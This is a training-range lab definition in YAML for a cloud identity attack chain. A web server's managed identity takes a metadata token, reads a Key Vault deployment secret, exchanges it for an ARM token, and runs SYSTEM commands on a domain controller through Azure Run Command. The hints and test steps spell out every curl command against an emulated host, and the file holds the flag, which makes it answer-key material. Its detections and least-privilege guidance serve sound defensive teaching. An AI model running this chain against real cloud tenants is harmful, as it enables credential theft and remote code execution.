@@ -1,0 +1,218 @@
+title: "Cloud Identity Path: Managed Identity to Azure Run Command"
+category: authentication
+difficulty: advanced
+estimated_time: 80
+prerequisites:
+  - identity-1-3-nhi-oauth-abuse
+# By completion students will be able to:
+learning_outcomes:
+  - Request an instance metadata token from a compromised workload and name the resource it is scoped to
+  - Read a Key Vault secret with the managed identity token and identify the deployment client secret
+  - Exchange the client secret for an Azure Resource Manager token through the OAuth client-credentials grant
+  - Run a command as SYSTEM on a virtual machine through Azure Run Command and rewrite a Custom Script Extension
+  - Recommend least-privilege identity, role, Key Vault, and PIM controls with detection queries for each step
+mapped_skills:
+  - identity_access
+  - incident_forensics
+assessment_criteria:
+  - Submit the correct flag.
+  - Pass every automated test step in the lab manifest.
+  - Write an incident timeline from the metadata token request through the Run Command execution.
+  - Write one detection query for Key Vault secret access by a VM identity and one for Azure Run Command or extension writes.
+analyst_finding_required: true
+learning_concepts:
+  - managed identity
+  - instance metadata service
+  - Key Vault
+  - OAuth client credentials
+  - Azure Run Command
+  - cloud detection
+competency_tags:
+  - identity.managed_identity
+  - identity.key_vault
+  - identity.cloud_privilege
+  - forensics.detection
+defensive_skills:
+  - least_privilege_managed_identity
+  - scope_key_vault_access_policies
+  - audit_key_vault_secret_reads
+  - remove_broad_vm_contributor_roles
+  - require_pim_for_privileged_roles
+  - alert_on_run_command_and_extension_writes
+evidence_required:
+  - flag
+  - request_and_response
+  - command_output
+  - detection_rule
+  - timeline
+  - report
+report_questions:
+  - Which response proved the web server's managed identity could read the deployment client secret?
+  - How did one Key Vault secret turn into SYSTEM execution on a domain controller?
+  - What does the evidence not prove about which other virtual machines or secrets were accessed?
+  - Which role assignment and Key Vault permission would have stopped the chain at the first step?
+  - What Azure Activity or Key Vault log signal would you record before escalating?
+mitre_attack:
+  - tactic: Credential Access
+    technique: T1552.001
+    technique_name: Unsecured Credentials in Files
+    detection: Alert when a managed identity token requests Key Vault secrets or when a workload identity lists secrets outside its normal baseline.
+  - tactic: Execution
+    technique: T1059
+    technique_name: Command and Scripting Interpreter
+    detection: Alert on MICROSOFT.COMPUTE/VIRTUALMACHINES/RUNCOMMAND/ACTION and EXTENSIONS/WRITE operations from unexpected callers or IP addresses.
+  - tactic: Privilege Escalation
+    technique: T1078.004
+    technique_name: Cloud Accounts
+    detection: Alert on client-credential token exchanges for deployment applications and on OAuth password grants that skip MFA.
+owner: "OpenCyberRange Curriculum"
+content_version: "1.0.0"
+reviewed_at: "2026-12-23"
+review_status: "authored 2026-12-23; static validation passed; live walkthrough pending"
+description: "A compromised web server's managed identity reads a Key Vault secret for the deployment app. Use the app's client secret to obtain an Azure Resource Manager token and run a script as SYSTEM on a domain controller, then document the least-privilege fixes and detections."
+visibility: public
+week: 2
+flag: "OCR{m4n4g3d_1d3nt1ty_t0_system}"
+tools:
+  - browser
+  - terminal
+  - curl
+scenario: |
+  Trailline's payment portal runs on an Azure virtual machine named web01. The
+  virtual machine has a system-assigned managed identity with read access to
+  Key Vault. Key Vault stores a client secret for MizanPay-Deploy, the
+  deployment application used by the operations team, which holds the Virtual
+  Machine Contributor role across the production resource group.
+
+  You have a foothold on web01 through a web shell. Use only the cloud
+  endpoints reachable from that host to see how far the managed identity
+  reaches: obtain a token, read the deployment secret, exchange it for an Azure
+  Resource Manager token, and run a script as SYSTEM on dc01. Recover the
+  assessment token and record the timeline and detection rules for the
+  incident report.
+
+  This is a safe, simulated target. The cloud endpoints are emulated in the
+  lab container with fictional training data.
+troubleshooting: 'The metadata endpoint requires the header Metadata: true, just like the real instance metadata service. Pass the Key Vault token as Authorization: Bearer imds-kv-token-9f2b4d. The token exchange expects form-encoded client_credentials fields and returns the ARM token used by the Run Command endpoint. The flag file is C:\Windows\Temp\flag.txt.'
+defensive_takeaways: "Do not give a workload identity broad Key Vault secret read access, especially to deployment credentials. Use workload identity federation or short-lived credentials instead of stored client secrets, scope deployment roles to specific resources and operations, and require PIM activation for privileged roles. Alert on Key Vault SecretGet and SecretList by VM identities, on Run Command and extension writes, and on client-credentials and password grants from unusual locations."
+difficulty_evidence: "Static walkthrough of the simulated metadata, Key Vault, token, and ARM endpoints and the lab test steps; live harness walkthrough not recorded; declared difficulty 'advanced' retained as provisional."
+difficulty_evidence_source: validator_and_static_walkthrough
+difficulty_evidence_sample: 1
+difficulty_evidence_quality: provisional
+difficulty_evidence_reviewed_at: "2026-12-23"
+workbook: "wiki/range/identity/CH_IAM01_Identity_And_Access/06_Managed_Identity_To_RunCommand/"
+
+hostnames:
+  - ip_offset: "95"
+    hostname: "web01-cloud.lab"
+    description: "Simulated cloud control plane reachable from web01 (HTTP 8080)"
+
+topology:
+  nodes:
+    - id: "cloud"
+      label: "web01 managed identity and cloud control plane"
+      type: "server"
+      ip_offset: "95"
+      ports: [8080]
+      services: ["http"]
+      x: 1
+      y: 1
+
+hints:
+  - text: |
+      Open http://web01-cloud.lab:8080 and read the endpoint list. Request an
+      instance token for the Key Vault resource and include the Metadata header:
+
+      curl -s -H 'Metadata: true' \
+        'http://web01-cloud.lab:8080/metadata/identity/oauth2/token?resource=https://vault.azure.net'
+    unlock_after_minutes: 10
+
+  - text: |
+      Use the Key Vault token as a bearer token to list secrets, then read
+      mizanpay-deploy-client-secret:
+
+      curl -s -H 'Authorization: Bearer <token>' \
+        http://web01-cloud.lab:8080/keyvault/secrets/mizanpay-deploy-client-secret
+    unlock_after_minutes: 20
+
+  - text: |
+      Exchange the client secret at /oauth2/token with
+      grant_type=client_credentials, client_id
+      782c556c-af34-415b-be50-660359cdeb8d, and the secret value. Then POST a
+      script to /arm/vms/dc01/runCommand with the returned bearer token.
+    unlock_after_minutes: 35
+
+  - text: |
+      Run 'whoami' first to confirm SYSTEM, then read
+      C:\Windows\Temp\flag.txt. Open /logs/incident to see the Activity log
+      lines a defender would correlate.
+    unlock_after_minutes: 55
+
+test:
+  steps:
+    - name: "Cloud control plane health endpoint responds"
+      command: "curl -s -o /dev/null -w '%{http_code}' http://{target.cloud}:8080/health"
+      expect: "200"
+      timeout: 20
+
+    - name: "The metadata endpoint rejects requests without the Metadata header"
+      command: >-
+        curl -s -o /dev/null -w '%{http_code}'
+        "http://{target.cloud}:8080/metadata/identity/oauth2/token?resource=https://vault.azure.net"
+      expect: "400"
+      timeout: 20
+
+    - name: "The web01 managed identity receives a Key Vault token"
+      command: >-
+        curl -s -H 'Metadata: true'
+        "http://{target.cloud}:8080/metadata/identity/oauth2/token?resource=https://vault.azure.net" |
+        grep -o 'imds-kv-token-9f2b4d'
+      expect: "imds-kv-token-9f2b4d"
+      timeout: 20
+
+    - name: "The Key Vault token reads the deployment client secret"
+      command: >-
+        curl -s -H 'Authorization: Bearer imds-kv-token-9f2b4d'
+        http://{target.cloud}:8080/keyvault/secrets/mizanpay-deploy-client-secret |
+        grep -o 'deploy-secret-2f9a7c3e'
+      expect: "deploy-secret-2f9a7c3e"
+      timeout: 20
+
+    - name: "The deployment client secret is exchanged for an ARM token"
+      command: >-
+        curl -s -X POST
+        -d 'grant_type=client_credentials&client_id=782c556c-af34-415b-be50-660359cdeb8d&client_secret=deploy-secret-2f9a7c3e&scope=https://management.azure.com/.default'
+        http://{target.cloud}:8080/oauth2/token | grep -o 'arm-deploy-token-782c556c'
+      expect: "arm-deploy-token-782c556c"
+      timeout: 20
+
+    - name: "Azure Run Command executes a script as SYSTEM on dc01"
+      command: >-
+        curl -s -X POST -H 'Authorization: Bearer arm-deploy-token-782c556c'
+        --data-urlencode 'script=whoami'
+        http://{target.cloud}:8080/arm/vms/dc01/runCommand | grep -o 'SYSTEM'
+      expect: "SYSTEM"
+      timeout: 20
+
+    - name: "The Custom Script Extension accepts a rewritten command"
+      command: >-
+        curl -s -X POST -H 'Authorization: Bearer arm-deploy-token-782c556c'
+        --data-urlencode 'commandToExecute=whoami'
+        http://{target.cloud}:8080/arm/vms/dc01/extensions/mzc-bootstrap | grep -o 'Succeeded'
+      expect: "Succeeded"
+      timeout: 20
+
+    - name: "The incident log records Run Command activity"
+      command: >-
+        curl -s http://{target.cloud}:8080/logs/incident |
+        grep -o 'RUNCOMMAND/ACTION' | head -n 1
+      expect: "RUNCOMMAND/ACTION"
+      timeout: 20
+
+    - name: "Azure Run Command recovers the assessment token from dc01"
+      command: >-
+        curl -s -X POST -H 'Authorization: Bearer arm-deploy-token-782c556c'
+        --data-urlencode 'script=type C:\Windows\Temp\flag.txt'
+        http://{target.cloud}:8080/arm/vms/dc01/runCommand | grep -o 'OCR{[^}]*}'
+      expect: "OCR{m4n4g3d_1d3nt1ty_t0_system}"
+      timeout: 20
